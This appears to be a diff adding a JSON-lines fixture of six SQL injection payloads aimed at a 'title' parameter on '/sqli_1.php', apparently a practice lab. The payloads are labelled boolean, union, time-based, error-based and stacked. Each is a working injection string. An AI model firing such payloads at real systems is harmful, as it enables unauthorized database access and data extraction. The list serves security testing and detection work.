@@ -1,0 +1,6 @@
+{"path": "/sqli_1.php", "method": "GET", "location": "query", "param": "title", "raw": "Iron%' OR '1'='1'-- ", "decoded": "Iron%' OR '1'='1'-- ", "family": "boolean"}
+{"path": "/sqli_1.php", "method": "GET", "location": "query", "param": "title", "raw": "Iron%' AND '1'='2'-- ", "decoded": "Iron%' AND '1'='2'-- ", "family": "boolean"}
+{"path": "/sqli_1.php", "method": "GET", "location": "query", "param": "title", "raw": "Iron%' UNION SELECT 1,2,3,4,5,6,7-- ", "decoded": "Iron%' UNION SELECT 1,2,3,4,5,6,7-- ", "family": "union"}
+{"path": "/sqli_1.php", "method": "GET", "location": "query", "param": "title", "raw": "Iron%' AND SLEEP(2)-- ", "decoded": "Iron%' AND SLEEP(2)-- ", "family": "time"}
+{"path": "/sqli_1.php", "method": "GET", "location": "query", "param": "title", "raw": "Iron%' AND extractvalue(1,concat(0x7e,database()))-- ", "decoded": "Iron%' AND extractvalue(1,concat(0x7e,database()))-- ", "family": "error"}
+{"path": "/sqli_1.php", "method": "GET", "location": "query", "param": "title", "raw": "Iron%'; SELECT 1-- ", "decoded": "Iron%'; SELECT 1-- ", "family": "stacked"}
